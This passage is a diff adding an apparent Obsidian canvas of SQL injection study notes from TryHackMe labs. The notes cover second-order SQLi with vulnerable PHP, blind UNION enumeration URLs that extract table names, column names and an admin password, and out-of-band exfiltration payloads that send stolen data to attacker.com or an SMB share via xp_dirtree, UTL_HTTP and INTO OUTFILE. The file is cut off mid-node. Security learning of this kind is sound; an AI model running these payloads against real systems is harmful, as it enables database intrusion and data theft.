@@ -1,0 +1,2806 @@
+{
+  "nodes": [
+    {
+      "id": "a2ea00015a3e7d8c",
+      "type": "group",
+      "x": -6920,
+      "y": -6960,
+      "width": 14720,
+      "height": 13920,
+      "label": "SQL ( Structred Query Language )"
+    },
+    {
+      "id": "5844c71baa20936b",
+      "type": "group",
+      "x": 839,
+      "y": -6640,
+      "width": 6803,
+      "height": 5207,
+      "label": "SQLi"
+    },
+    {
+      "id": "1f5a76d140d8c4e4",
+      "type": "group",
+      "x": -6720,
+      "y": -6630,
+      "width": 4680,
+      "height": 4240,
+      "label": "Foundation "
+    },
+    {
+      "id": "83d6fb18e1076add",
+      "type": "group",
+      "x": 839,
+      "y": 1200,
+      "width": 6481,
+      "height": 2784,
+      "label": "Out-of-Band SQL Injection ( OOB )"
+    },
+    {
+      "id": "5b18a35f4a3b5aaf",
+      "type": "group",
+      "x": -6720,
+      "y": 1610,
+      "width": 4720,
+      "height": 2720,
+      "label": "SQLi Evasion Methods and Payloads"
+    },
+    {
+      "id": "eefb8e5711c0d5d3",
+      "type": "group",
+      "x": -6720,
+      "y": -1750,
+      "width": 3520,
+      "height": 2800,
+      "label": "Database Connection"
+    },
+    {
+      "id": "282e18ca041c0740",
+      "type": "group",
+      "x": -3390,
+      "y": 4880,
+      "width": 5600,
+      "height": 1680,
+      "label": "HTTP Header Injections"
+    },
+    {
+      "id": "ec2945a9448fae87",
+      "type": "group",
+      "x": 839,
+      "y": -870,
+      "width": 4801,
+      "height": 1480,
+      "label": "Second Order SQL Injection (Rare)"
+    },
+    {
+      "id": "2eeca9642cadbf9d",
+      "type": "group",
+      "x": -6640,
+      "y": -1590,
+      "width": 3280,
+      "height": 1680,
+      "label": "PHP"
+    },
+    {
+      "id": "5f57da6a5bd25ac7",
+      "type": "group",
+      "x": 1229,
+      "y": 2810,
+      "width": 4011,
+      "height": 995,
+      "label": "Channel - 2   Data/Exfiltration Channel (SMB)"
+    },
+    {
+      "id": "3de53b7f0285657e",
+      "type": "group",
+      "x": 2320,
+      "y": 1400,
+      "width": 3200,
+      "height": 1100,
+      "label": "Channel - 1   Attack Channel (HTTP)"
+    },
+    {
+      "id": "a7ac24995b33046a",
+      "type": "group",
+      "x": 6640,
+      "y": -3997,
+      "width": 880,
+      "height": 1377,
+      "label": "SQL Injection Functions "
+    },
+    {
+      "id": "c39e86b2cb46aeb6",
+      "type": "group",
+      "x": 5718,
+      "y": -6480,
+      "width": 1084,
+      "height": 1060,
+      "label": "Database Enum"
+    },
+    {
+      "id": "320ea5b9209cb48e",
+      "type": "group",
+      "x": 1320,
+      "y": 2920,
+      "width": 1319,
+      "height": 640,
+      "label": "Setup"
+    },
+    {
+      "id": "c69791b178ecfcf1",
+      "type": "group",
+      "x": 2634,
+      "y": -1950,
+      "width": 1758,
+      "height": 471,
+      "label": "Enum Column"
+    },
+    {
+      "id": "6611a59aade10bec",
+      "type": "group",
+      "x": 5462,
+      "y": -2655,
+      "width": 740,
+      "height": 1062,
+      "label": "Sqlmap"
+    },
+    {
+      "id": "91ab9250e73196da",
+      "type": "group",
+      "x": 4614,
+      "y": -3200,
+      "width": 1808,
+      "height": 420,
+      "label": "Database Enumeration"
+    },
+    {
+      "id": "57ca723eed197f35",
+      "type": "group",
+      "x": 970,
+      "y": -1950,
+      "width": 1504,
+      "height": 440,
+      "label": "Enum Tables"
+    },
+    {
+      "id": "388fb65367522d6a",
+      "type": "group",
+      "x": 4073,
+      "y": -2620,
+      "width": 1239,
+      "height": 513,
+      "label": "Data Dump"
+    },
+    {
+      "id": "7a81fc9f90a016e6",
+      "type": "group",
+      "x": -6550,
+      "y": 310,
+      "width": 920,
+      "height": 620,
+      "label": "Python"
+    },
+    {
+      "id": "3835bb5585b5612b",
+      "type": "group",
+      "x": 2762,
+      "y": -2600,
+      "width": 1160,
+      "height": 488,
+      "label": "Database Enum"
+    },
+    {
+      "id": "38e16507499e4b7c",
+      "type": "group",
+      "x": -5380,
+      "y": 290,
+      "width": 840,
+      "height": 660,
+      "label": "Node"
+    },
+    {
+      "id": "80a6382c69acb627",
+      "type": "group",
+      "x": 6760,
+      "y": -5052,
+      "width": 640,
+      "height": 820,
+      "label": "SQL Injection Detection Payloads"
+    },
+    {
+      "id": "d573ed3179b2d24e",
+      "type": "group",
+      "x": 2842,
+      "y": -3520,
+      "width": 671,
+      "height": 693,
+      "label": "Auth Bypass"
+    },
+    {
+      "id": "48da7dfb37dbbdc6",
+      "type": "group",
+      "x": 5639,
+      "y": -4512,
+      "width": 657,
+      "height": 678,
+      "label": "NULL"
+    },
+    {
+      "id": "802d7b78d5595e14",
+      "type": "group",
+      "x": 5883,
+      "y": -5320,
+      "width": 657,
+      "height": 678,
+      "label": "UNION"
+    },
+    {
+      "id": "1f6dd455e69d262d",
+      "type": "group",
+      "x": 4802,
+      "y": -4488,
+      "width": 643,
+      "height": 630,
+      "label": "ORDER BY"
+    },
+    {
+      "id": "4642ff3c28abd58b",
+      "type": "group",
+      "x": -3000,
+      "y": -3050,
+      "width": 820,
+      "height": 470,
+      "label": "List of DBMS & Ports"
+    },
+    {
+      "id": "0a04138766a824df",
+      "type": "group",
+      "x": 970,
+      "y": -2964,
+      "width": 559,
+      "height": 609,
+      "label": "Confirm Injection even there was no error"
+    },
+    {
+      "id": "252aaca3c8a4d205",
+      "type": "group",
+      "x": 5762,
+      "y": -6400,
+      "width": 500,
+      "height": 550,
+      "label": "Enum Database Name"
+    },
+    {
+      "id": "295149e74cb66e8f",
+      "type": "group",
+      "x": 4614,
+      "y": -3600,
+      "width": 655,
+      "height": 320,
+      "label": "Confirm Injection"
+    },
+    {
+      "id": "fbfdadfcd76c8e8f",
+      "type": "group",
+      "x": 4241,
+      "y": 1481,
+      "width": 1238,
+      "height": 159,
+      "label": "Why OOB ?"
+    },
+    {
+      "id": "8aeb936eefa4c763",
+      "type": "group",
+      "x": 2194,
+      "y": -2522,
+      "width": 440,
+      "height": 437,
+      "label": "UNION"
+    },
+    {
+      "id": "a3fa7a2638ff922a",
+      "type": "group",
+      "x": 1722,
+      "y": -2551,
+      "width": 400,
+      "height": 391,
+      "label": "NULL"
+    },
+    {
+      "id": "12b9444fb0805e72",
+      "type": "group",
+      "x": 6315,
+      "y": -5760,
+      "width": 450,
+      "height": 313,
+      "label": "Column Enum"
+    },
+    {
+      "id": "1758e8f19903a666",
+      "type": "group",
+      "x": 6320,
+      "y": -6151,
+      "width": 440,
+      "height": 301,
+      "label": "Table Enum"
+    },
+    {
+      "id": "3a2b3afa7973d9e2",
+      "type": "group",
+      "x": 5792,
+      "y": -5760,
+      "width": 439,
+      "height": 300,
+      "label": "Data Dump"
+    },
+    {
+      "id": "6507b464ee0f08dc",
+      "type": "group",
+      "x": 6320,
+      "y": -6400,
+      "width": 440,
+      "height": 150,
+      "label": "Enum DB Version"
+    },
+    {
+      "id": "47749a79ec5e8c51",
+      "type": "group",
+      "x": -720,
+      "y": -4570,
+      "width": 260,
+      "height": 100,
+      "label": "SQL Injection"
+    },
+    {
+      "id": "7c37c721a6660e65",
+      "type": "group",
+      "x": -720,
+      "y": -400,
+      "width": 260,
+      "height": 100,
+      "label": "Implementation"
+    },
+    {
+      "id": "dae8073741a4bc54",
+      "type": "group",
+      "x": -720,
+      "y": 2910,
+      "width": 260,
+      "height": 100,
+      "label": "Bypass & Advance"
+    },
+    {
+      "id": "432edc01f36c492e",
+      "type": "text",
+      "text": "",
+      "x": 760,
+      "y": -386,
+      "width": 50,
+      "height": 70
+    },
+    {
+      "id": "bbd5b8aa2e91bca9",
+      "type": "text",
+      "text": "Implementation",
+      "x": -700,
+      "y": -381,
+      "width": 220,
+      "height": 60
+    },
+    {
+      "id": "c9eb26423c928a5e",
+      "type": "text",
+      "text": "## Second-Order SQL Injection\n\nMost SQL injection happens instantly — you send a payload, and it runs in the very next query. Second-order SQLi is different: your input gets **stored safely first**, and only turns dangerous **later**, when the application pulls it back out of the database and uses it — unsafely this time — in a completely different query.\n\nThink of it as a delayed-action attack. The “trigger” and the “explosion” happen in two separate places.\n\n### Basic example\n\nA site has a registration form that saves new usernames using a safe, parameterized query:\n\n```sql\nINSERT INTO users (username, password) VALUES (?, ?)\n```\n\nThe attacker registers with this username:\n\n```\nadmin'--\n```\n\nBecause the insert is parameterized, the string is stored **exactly as typed**, safely, as plain text. No error, nothing breaks, nothing looks suspicious. At this point the app looks completely secure.\n\nLater, a different part of the same app — say a “change password” feature — reads that stored username back from the database and builds a new query by just gluing the value into a string:\n\n```sql\nquery = \"UPDATE users SET password='newpass' WHERE username='\" + storedUsername + \"'\"\n```\n\nSince `storedUsername` is now `admin'--`, the final query becomes:\n\n```sql\nUPDATE users SET password='newpass' WHERE username='admin'--'\n```\n\nThe `--` comments out everything after it, including the trailing quote, so the real condition left running is just:\n\n```sql\nWHERE username='admin'\n```\n\n**Result:** the attacker changes **admin’s** password instead of their own — and they never had to inject anything directly into this query. The malicious payload traveled through the database first.\n\n### Why it’s dangerous and easy to miss\n\n- The entry point (registration) and the execution point (password change) are **two different features**, possibly built by different developers, possibly tested separately.\n- Nothing breaks at the moment of injection, so manual testers and automated scanners checking for an immediate reaction usually find nothing and move on.\n- It can hide inside totally ordinary-looking fields: usernames, display names, addresses, order notes, support tickets — anything that gets saved and reused somewhere else later.\n\n### Common places it shows up\n\n**1. Stored-value reuse**  \nA value saved during one action (profile update, registration) is later concatenated unsafely into a query triggered by a different action (password reset, admin panel, account lookup).\n\n**2. Background jobs / batch processing**  \nInput is stored safely through the web form, but a separate backend process — a scheduled report, data export, or cron job — later builds a raw SQL query from that stored value without the same protections the form had.\n\n**3. Cross-feature injection**  \nThe stored value resurfaces somewhere unrelated to where it was entered — an admin dashboard’s search/filter, an internal logging system, or an internal API that assumed the data was already “safe” since it came from the database.\n\n### How to find it (testing approach)\n\nSince nothing visibly breaks on submission, you have to **trace the data**, not just test the input field:\n\n1. Submit a SQLi payload into any field that gets **stored** (not one that’s queried immediately).\n2. Confirm it saved exactly as typed (no error, no visible reaction expected).\n3. Go through every other feature of the app that might later **read and reuse** that stored value.\n4. Check if any of those features build a new query by concatenating the stored value instead of using parameterized queries.\n5. Trigger that feature and watch for the injection to fire there instead.\n\n**Key takeaway:** safe handling at the _input_ stage doesn’t guarantee safety — every place a stored value gets reused in a new query needs its own protection too.",
+      "x": 890,
+      "y": -630,
+      "width": 619,
+      "height": 720
+    },
+    {
+      "id": "bfb443bb9921a4d9",
+      "type": "file",
+      "file": "images/Pasted image 20261108104244.png",
+      "x": 1960,
+      "y": -733,
+      "width": 400,
+      "height": 332
+    },
+    {
+      "id": "0ec454a10a93099a",
+      "type": "text",
+      "text": "```php\n if (isset($_POST['submit'])) {\n\n    $ssn = $conn->real_escape_string($_POST['ssn']);\n\n    $book_name = $conn->real_escape_string($_POST['book_name']);\n\n    $author = $conn->real_escape_string($_POST['author']);\n\n    $sql = \"INSERT INTO books (ssn, book_name, author) VALUES ('$ssn', '$book_name', '$author')\";\n\n    if ($conn->query($sql) === TRUE) {\n\n        echo \"<p class='text-green-500'>New book added successfully</p>\";\n\n    } else {\n\n        echo \"<p class='text-red-500'>Error: \" . $conn->error . \"</p>\";\n\n    }\n\n}\n```",
+      "x": 1809,
+      "y": -148,
+      "width": 702,
+      "height": 590
+    },
+    {
+      "id": "194ffe9c7321ac60",
+      "type": "text",
+      "text": "### Out-of-Band (OOB) SQL Injection\n\n#### When to use OOB\n\nOnly when **everything else fails**:\n\n- In-Band won’t work → no results/errors shown on page\n- Boolean-based won’t work → page looks the same no matter what\n- Time-based won’t work → network too unstable, or `SLEEP()` is blocked\n- Output is sanitized, encoded, or suppressed by stored procedures / app-level constraints, so even a successful query gives you nothing back on the page\n\n**One requirement must be true:** the database server itself can reach an external resource — internet (DNS/HTTP) or at least the local network (SMB). If outbound access is fully blocked, OOB is impossible.\n\n---\n\n#### How it works (2 channels)\n\n| Channel            | What it is                                                                                                    |\n| ------------------ | ------------------------------------------------------------------------------------------------------------- |\n| **Attack channel** | Your normal injection request to the web app                                                                  |\n| **Data channel**   | A _separate_ outbound request (DNS, HTTP, or SMB) the database makes to your server, carrying the stolen data |\n\nYou never see the data on the page — it shows up on your own listening server/share instead. This is also why OOB is stealthier: IDS/WAFs that monitor and log _response content_ for suspicious data never see anything, since the exfiltration never travels back through the application’s response channel at all.\n\n---\n\n#### Techniques by database engine\n\n| DB Engine           | Primary Technique                          | Channel                                             | Notes                                                       |\n| ------------------- | ------------------------------------------ | --------------------------------------------------- | ----------------------------------------------------------- |\n| **MySQL / MariaDB** | `SELECT ... INTO OUTFILE` or `LOAD_FILE()` | File write → SMB/HTTP read, or UNC-path DNS trigger | Subject to `secure_file_priv` restrictions (see below)      |\n| **MSSQL**           | `xp_cmdshell` + `bcp`                      | SMB share                                           | Requires `xp_cmdshell` enabled (off by default)             |\n| **MSSQL**           | `xp_dirtree` / `xp_fileexist`              | DNS (UNC path lookup)                               | Often available even when `xp_cmdshell` is locked down      |\n| **MSSQL**           | `OPENROWSET` / `BULK INSERT`               | HTTP/file                                           | Interacts with external data sources directly               |\n| **Oracle**          | `UTL_HTTP` package                         | HTTP request                                        | Sends data as a URL parameter to attacker-controlled server |\n| **Oracle**          | `UTL_FILE` package                         | File write                                          | Similar constraints to MySQL’s OUTFILE                      |\n\n---\n\n#### MySQL: `INTO OUTFILE` → SMB exfiltration\n\n```sql\n1'; SELECT @@version INTO OUTFILE '\\\\\\\\ATTACKBOX_IP\\\\logs\\\\out.txt'; --\n```\n\n**Dissected:**\n\n- `1'` — closes the original string in the vulnerable query\n- `;` — terminates the first statement (requires a sink that supports stacked/multi-queries, e.g. `mysqli::multi_query`)\n- `SELECT @@version INTO OUTFILE '\\\\ATTACKBOX_IP\\logs\\out.txt';` — writes the query result to an SMB share you control\n- `--` — comments out the rest of the original query to avoid a syntax error\n\n**Setup to catch it (attacker side, using Impacket):**\n\n```bash\ncd /opt/impacket/examples\nsmbserver.py -smb2support -comment \"My Logs Server\" -debug logs /tmp\n```\n\nThen connect to verify receipt:\n\n```bash\nsmbclient //ATTACKBOX_IP/logs -U guest -N\nls\n```\n\nThe exfiltrated data lands in `/tmp/out.txt` on the attacking machine — fully out-of-band from the HTTP response the app returned.\n\nWorks on both Windows and Linux MySQL hosts, but UNC-path (`\\\\host\\share`) writes are native to Windows; Linux needs the share mounted or accessed via `smbclient`.\n\n---\n\n#### MySQL: DNS exfiltration variant\n\n```sql\nSELECT LOAD_FILE(CONCAT('\\\\\\\\', (SELECT database()), '.attacker.com\\\\share'));\n```\n\n**What happens:**\n\n1. Gets the database name (e.g. `webapp_db`)\n2. Builds a fake UNC path: `\\\\webapp_db.attacker.com\\share`\n3. MySQL attempts to resolve that path → triggers a DNS lookup\n4. Your DNS server logs `webapp_db.attacker.com` → that’s the stolen data\n\nWorks best on **Windows-based MySQL servers**, since UNC-path resolution is a Windows networking behavior.\n\n> **MySQL/MariaDB has no native HTTP or DNS function.** True HTTP exfiltration (`http_post()`-style calls) or DNS lookups beyond the UNC-path trick require a custom **User Defined Function (UDF)** or external script support — not something available out of the box, and installing a UDF itself typically requires elevated privileges.\n\n---\n\n#### MSSQL: three tricks\n\n**1. `xp_dirtree`** — forces a DNS/SMB lookup, often available even when other extended procedures are locked down:\n\n```sql\nEXEC master..xp_dirtree '\\\\attacker.com\\share';\n```\n\n**2. xp_fileexist** — similar DNS/UNC trigger, used when `xp_dirtree` is filtered:\n\n```sql\nEXEC master..xp_fileexist '\\\\attacker.com\\share\\file.txt';\n```\n\nBoth `xp_dirtree` and `xp_fileexist` are part of the `master` database’s extended stored procedures and are often left enabled by default even in locked-down MSSQL instances, since admins tend to focus on disabling `xp_cmdshell` (the obviously dangerous one) while overlooking these.\n\n**3. xp_cmdshell + bcp** — full command execution, writing query output to an SMB share:\n\n```sql\nEXEC xp_cmdshell 'bcp \"SELECT sensitive_data FROM users\" queryout \"\\\\10.10.58.187\\logs\\out.txt\" -c -T';\n```\n\nDissected:\n\n- `xp_cmdshell` — runs an OS-level shell command from within SQL Server (disabled by default since SQL Server 2005; must be explicitly enabled via `sp_configure`)\n- `bcp` — the Bulk Copy Program utility, used here to run a query and export its results\n- `queryout \"\\\\10.10.58.187\\logs\\out.txt\"` — writes the output to a UNC path, i.e. your SMB share\n- `-c -T` — `-c` specifies character data format, `-T` uses a trusted connection instead of prompting for SQL credentials\n\nBecause `xp_cmdshell` is disabled by default, attackers generally only reach for it if they’ve already escalated privileges or found it pre-enabled — `xp_dirtree`/`xp_fileexist` are the more commonly viable first attempts.\n\n**Encoding data for exfiltration via DNS (MSSQL variant):**\n\n```sql\nDECLARE @data VARCHAR(1024)\nSELECT @data = (SELECT TOP 1 password FROM users)\nEXEC('master..xp_dirtree \"\\\\' + @data + '.attacker.com\\share\"')\n```\n\nThis concatenates stolen data directly into the hostname of the lookup, so it shows up in your DNS server’s query logs — useful when data is short (usernames, hashes, single column values) since DNS labels have a 63-character limit per subdomain segment.\n\n### Oracle: UTL_HTTP exfiltration\n\n```sql\nSELECT UTL_HTTP.REQUEST('http://attacker.com/exfil?data=' || (SELECT password FROM users WHERE ROWNUM=1)) FROM dual;\n```\n\n- `UTL_HTTP.REQUEST()` performs an HTTP GET and returns the response body\n- Concatenating the stolen value into the query string means it arrives at the attacker’s web server logs as soon as Oracle evaluates the expression — no multi-query or stacked query needed, since it’s a single SELECT\n- Requires the `UTL_HTTP` package to have execute privileges granted to the current user, which is common in default Oracle installs but increasingly restricted in hardened ones\n\nOracle also supports exfiltration via **error-based OOB**, forcing a DNS lookup through malformed XML/XXE-style functions such as `UTL_INADDR.GET_HOST_ADDRESS()`:\n\n```sql\nSELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT password FROM users WHERE ROWNUM=1) || '.attacker.com') FROM dual;\n```\n\nThis resolves the stolen value as a DNS hostname lookup, logged on your authoritative DNS server — functionally identical in spirit to the MSSQL `xp_dirtree` trick above.\n\n### The `secure_file_priv` obstacle (MySQL/MariaDB)\n\n|Setting|Effect|\n|---|---|\n|`secure_file_priv = NULL`|File import/export entirely disabled|\n|`secure_file_priv = '/some/path/'`|Reads/writes restricted to that directory only|\n|`secure_file_priv = ''` (empty string)|No restriction — attacker can write anywhere the MySQL process has OS permissions|\n\nSince attackers typically can’t directly query this variable through a blind/OOB-only injection point, the practical approach is trial and error: attempt `INTO OUTFILE` against a few likely-writable paths (`/tmp/`, `/var/www/html/`, etc.) and see whether the SMB/DNS callback fires. A failed write produces a SQL error on the _attack channel_ even though the goal is OOB — so error-based feedback can still help calibrate the payload even when the actual data exfiltration is out-of-band.\n\n### Detection and defense against OOB SQLi\n\n|Defense|Why it works|\n|---|---|\n|Egress filtering on the DB server|If the database host can’t resolve external DNS or open outbound HTTP/SMB connections, the OOB channel has nowhere to go — the single most effective control|\n|Disable dangerous features|`xp_cmdshell` off (default), restrict/revoke `UTL_HTTP`/`UTL_TCP` execute grants in Oracle, set `secure_file_priv` to a locked-down path or NULL in MySQL|\n|Parameterized queries|Same root fix as every other injection class — if input can’t break out of the data context, none of the stacked-query or concatenation tricks above execute at all|\n|Least privilege DB accounts|App’s DB user shouldn’t have `FILE` privilege (MySQL), `xp_cmdshell` execute rights (MSSQL), or `UTL_HTTP`/`UTL_FILE` grants (Oracle) unless absolutely required|\n|DNS/SMB egress monitoring|Logging and alerting on unexpected outbound DNS queries or SMB connections from database servers can catch exfiltration attempts even if the injection itself succeeds|\n|Disable multi-statement/stacked queries at the driver level|Many of the MySQL payloads above require `multi_query()` or equivalent; forcing single-statement execution (common in parameterized APIs) closes this off|\n\nThe throughline across every technique in this table, same as with encoding-based bypasses earlier: **OOB SQLi is still SQL injection** — it only becomes viable because the underlying query is unparameterized and the database happens to have outbound network capability. Fix the injection at the query-construction layer and the entire OOB channel, DNS, SMB, or HTTP, becomes irrelevant regardless of what the database server can reach.",
+      "x": 960,
+      "y": 1320,
+      "width": 880,
+      "height": 1180
+    },
+    {
+      "id": "22615b84f09ad4d8",
+      "type": "text",
+      "text": "`real_escape_string()` (commonly used as `mysqli_real_escape_string()` in PHP, or `mysql_real_escape_string()` in the older, now-removed MySQL extension) is a function that takes a string and **escapes special characters** in it, so the string can be safely inserted into a SQL query as a literal value instead of being interpreted as SQL syntax.",
+      "x": 2760,
+      "y": 186,
+      "width": 692,
+      "height": 135
+    },
+    {
+      "id": "06ce1de408eabd46",
+      "type": "text",
+      "text": "The code uses the `real_escape_string()` method to escape special characters in the inputs. While this method can mitigate some risks of immediate SQL Injection by escaping single quotes and other SQL meta-characters, it does not secure the application against Second Order SQLi. The key issue here is the lack of parameterised queries, which is essential for preventing SQL injection attacks. When data is inserted using the `real_escape_string()` method, it might include payload characters that don't cause immediate harm but can be activated upon subsequent retrieval and use in another SQL query. For instance, inserting a book with a name like `Intro to PHP'; DROP TABLE books;--` might not affect the **INSERT** operation but could have serious implications if the book name is later used in another SQL context without proper handling.",
+      "x": 2710,
+      "y": -280,
+      "width": 792,
+      "height": 260
+    },
+    {
+      "id": "62b283c568a3c683",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'sqli_three' and table_name like 'u%';--\n\nhttps://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'sqli_three' and table_name like 'us%';--\n\nhttps://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'sqli_three' and table_name like 'use%';--",
+      "x": 1710,
+      "y": -1735,
+      "width": 744,
+      "height": 205
+    },
+    {
+      "id": "96dec3be5f028036",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.tables WHERE table_schema = 'sqli_three' and table_name like 'b%';--",
+      "x": 1069,
+      "y": -1682,
+      "width": 505,
+      "height": 100
+    },
+    {
+      "id": "618c7c826bd6571b",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='sqli_three' and TABLE_NAME='users' and COLUMN_NAME like 'a%';",
+      "x": 2707,
+      "y": -1680,
+      "width": 633,
+      "height": 122
+    },
+    {
+      "id": "934d3dd563313029",
+      "type": "file",
+      "file": "images/Pasted image 20261108104706.png",
+      "x": 2852,
+      "y": -750,
+      "width": 600,
+      "height": 389
+    },
+    {
+      "id": "ad36c957af645f6b",
+      "type": "text",
+      "text": "```bash\nhttp://10.66.133.28/oob/search_visitor.php?visitor_name=%27\n```",
+      "x": 2668,
+      "y": 1480,
+      "width": 1000,
+      "height": 80
+    },
+    {
+      "id": "754cf5425c92ae6f",
+      "type": "file",
+      "file": "images/Pasted image 20261107111446.png",
+      "x": 1745,
+      "y": -1886,
+      "width": 659,
+      "height": 131
+    },
+    {
+      "id": "dc720354d7fe5888",
+      "type": "file",
+      "file": "images/Pasted image 20261107111806.png",
+      "x": 2670,
+      "y": -1886,
+      "width": 727,
+      "height": 148
+    },
+    {
+      "id": "f2905d4c86f014a1",
+      "type": "file",
+      "file": "images/Pasted image 20261107111830.png",
+      "x": 3571,
+      "y": -1905,
+      "width": 707,
+      "height": 148
+    },
+    {
+      "id": "c0f4f7f8e9cbb7c6",
+      "type": "file",
+      "file": "images/Pasted image 20261107111419.png",
+      "x": 992,
+      "y": -1866,
+      "width": 660,
+      "height": 131
+    },
+    {
+      "id": "5086c55ea0878bba",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='sqli_three' and TABLE_NAME='users' and COLUMN_NAME like 'p%';\n\nhttps://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='sqli_three' and TABLE_NAME='users' and COLUMN_NAME like 'pa%';\n\nhttps://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 FROM information_schema.COLUMNS WHERE TABLE_SCHEMA='sqli_three' and TABLE_NAME='users' and COLUMN_NAME like 'password%';",
+      "x": 3476,
+      "y": -1738,
+      "width": 896,
+      "height": 239
+    },
+    {
+      "id": "f84145c8455c0a3e",
+      "type": "file",
+      "file": "images/Pasted image 20261109114905.png",
+      "x": 2380,
+      "y": 1740,
+      "width": 1576,
+      "height": 200
+    },
+    {
+      "id": "b648c6da0a3413dd",
+      "type": "text",
+      "text": "```sql\n$update_sql = \"UPDATE books SET book_name = '$new_book_name', author = '$new_author' WHERE ssn = '$ssn'; INSERT INTO logs (page) VALUES ('update.php');\";\n```",
+      "x": 3793,
+      "y": -789,
+      "width": 1098,
+      "height": 111
+    },
+    {
+      "id": "ca98e897afa58be9",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 where database() like '%';--",
+      "x": 2841,
+      "y": -2201,
+      "width": 462,
+      "height": 66
+    },
+    {
+      "id": "974eacd207744f44",
+      "type": "text",
+      "text": "```bash\nhttp://10.66.133.28/oob/search_visitor.php?visitor_name= 1'; SELECT @@version INTO OUTFILE '\\\\\\\\192.168.138.250\\\\logs\\\\ver.txt'; --\n```\n\n\n- `1'` — closes the original string in the vulnerable query\n- `;` — terminates the first statement (requires a sink that supports stacked/multi-queries, e.g. `mysqli::multi_query`)\n- `SELECT @@version INTO OUTFILE '\\\\ATTACKBOX_IP\\logs\\ver.txt';` — writes the query result to an SMB share you control\n- `--` — comments out the rest of the original query to avoid a syntax error",
+      "x": 2618,
+      "y": 2080,
+      "width": 1100,
+      "height": 220
+    },
+    {
+      "id": "47e121477a20284a",
+      "type": "text",
+      "text": "**In-band extraction failed** → page returned “no results found” with no error, no data, no behavioral difference.  \nThis confirms the classic OOB trigger condition: the query executes successfully server-side, but the _response channel itself_ gives nothing back — the app suppresses output, doesn’t echo errors, and shows identical behavior regardless of payload.  \n**Decision:** Since direct/in-band feedback is unavailable, data must be exfiltrated through a channel outside the HTTP response → this justifies invoking Channel-2.",
+      "x": 4261,
+      "y": 1501,
+      "width": 1198,
+      "height": 119
+    },
+    {
+      "id": "b36a4b37431bfb0f",
+      "type": "file",
+      "file": "images/Pasted image 20261109115419.png",
+      "x": 4200,
+      "y": 1823,
+      "width": 1259,
+      "height": 235
+    },
+    {
+      "id": "f71f2d418acdebcd",
+      "type": "file",
+      "file": "images/Pasted image 20261107111002.png",
+      "x": 2782,
+      "y": -2537,
+      "width": 580,
+      "height": 326
+    },
+    {
+      "id": "390ee93e07f74d50",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admindf' UNION SELECT NULL,NULL,NULL; --",
+      "x": 1754,
+      "y": -2286,
+      "width": 337,
+      "height": 106
+    },
+    {
+      "id": "5d53eecbe79a8808",
+      "type": "file",
+      "file": "images/Pasted image 20261107105827.png",
+      "x": 2214,
+      "y": -2502,
+      "width": 399,
+      "height": 226
+    },
+    {
+      "id": "08a07b5a478b1337",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username= admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '2%",
+      "x": 4093,
+      "y": -2327,
+      "width": 559,
+      "height": 72
+    },
+    {
+      "id": "6e8c7854eb5f9db0",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 where database() like 's%';--",
+      "x": 3430,
+      "y": -2243,
+      "width": 444,
+      "height": 75
+    },
+    {
+      "id": "a9d50a3900a5dfca",
+      "type": "file",
+      "file": "images/Pasted image 20261107111207.png",
+      "x": 3452,
+      "y": -2337,
+      "width": 400,
+      "height": 83
+    },
+    {
+      "id": "ef0c6b48e6f188e5",
+      "type": "text",
+      "text": "https://tryhackme.com/room/sqlinjectionintroduction",
+      "x": 4585,
+      "y": -1649,
+      "width": 488,
+      "height": 50
+    },
+    {
+      "id": "60d41cc7d0ec64b6",
+      "type": "text",
+      "text": "https://blog.deephacking.tech/en/posts/introduction-to-sql-injection/#fundamentals",
+      "x": 4585,
+      "y": -1599,
+      "width": 663,
+      "height": 50
+    },
+    {
+      "id": "650eb6ad45b58a8c",
+      "type": "text",
+      "text": "https://portswigger.net/web-security/sql-injection/cheat-sheet",
+      "x": 4585,
+      "y": -1699,
+      "width": 525,
+      "height": 50
+    },
+    {
+      "id": "f2f6e883d5cd0926",
+      "type": "text",
+      "text": "https://tryhackme.com/room/sqlinjectionlm",
+      "x": 4585,
+      "y": -1549,
+      "width": 428,
+      "height": 50
+    },
+    {
+      "id": "8b98b226176330d2",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admindf' UNION SELECT 1,2,3; --",
+      "x": 2251,
+      "y": -2211,
+      "width": 326,
+      "height": 106
+    },
+    {
+      "id": "20dcdc6724a86b86",
+      "type": "file",
+      "file": "images/Pasted image 20261107112722.png",
+      "x": 4093,
+      "y": -2437,
+      "width": 559,
+      "height": 84
+    },
+    {
+      "id": "4142541028f5a0ad",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username=admin123' UNION SELECT 1,2,3 where database() like 'u%';--",
+      "x": 3422,
+      "y": -2475,
+      "width": 460,
+      "height": 80
+    },
+    {
+      "id": "8ad84ed2e3c60c6c",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username= admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '384%",
+      "x": 4733,
+      "y": -2288,
+      "width": 559,
+      "height": 65
+    },
+    {
+      "id": "bd0ea882567b7ffc",
+      "type": "text",
+      "text": "https://website.thm/checkuser?username= admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '3%",
+      "x": 4733,
+      "y": -2479,
+      "width": 559,
+      "height": 65
+    },
+    {
+      "id": "7371f4ce4fce5b2c",
+      "type": "text",
